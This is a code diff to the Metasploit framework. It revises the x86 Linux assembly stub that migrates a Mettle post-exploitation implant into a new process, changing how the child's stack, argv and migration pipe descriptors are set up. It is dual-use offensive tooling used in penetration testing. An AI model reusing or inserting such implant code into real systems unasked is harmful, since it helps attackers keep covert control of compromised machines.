@@ -10,6 +10,8 @@ module Msf
 
     #
     # Starts a Mettle process image which reconnects using its embedded transport.
+    # @param opts [Hash] Options containing the ELF process image in :payload
+    # @return [String] Assembly for the child process
     #
     def generate_migrate(opts = {})
       entry_offset = elf_entry_point(opts.fetch(:payload))
@@ -18,21 +20,11 @@ module Msf
       pop eax                    ; discard source pid
       pop eax                    ; discard source transport fd
       pop esi                    ; process image address
-
-      ; Let the source HTTP transport finish its request before the child
-      ; starts polling the same passive URL.
-      sub esp, 8
-      mov dword [esp], 2
-      mov dword [esp + 4], 0
-      mov ebx, esp
-      xor ecx, ecx
-      mov eax, 162               ; nanosleep({ 2, 0 }, NULL)
-      int 0x80
-      add esp, 8
+      pop ebp                    ; migration pipe descriptors
 
       and esp, -16
-      add esp, 64
-      push 0x61                  ; argv[0] = "a"
+      sub esp, 4                 ; align the argc=3 initial stack
+      push 0x6d                  ; argv[0] = "m"
       mov edx, esp
 
       xor ebx, ebx
@@ -42,8 +34,10 @@ module Msf
       push 7                     ; AT_BASE type
       push ebx                   ; envp terminator
       push ebx                   ; argv terminator
+      push ebp                   ; argv[2] = migration pipe descriptors
+      push -1                    ; argv[1] = no inherited transport fd
       push edx                   ; argv[0]
-      push 1                     ; argc
+      push 3                     ; argc
 
       add esi, #{entry_offset}
       jmp esi
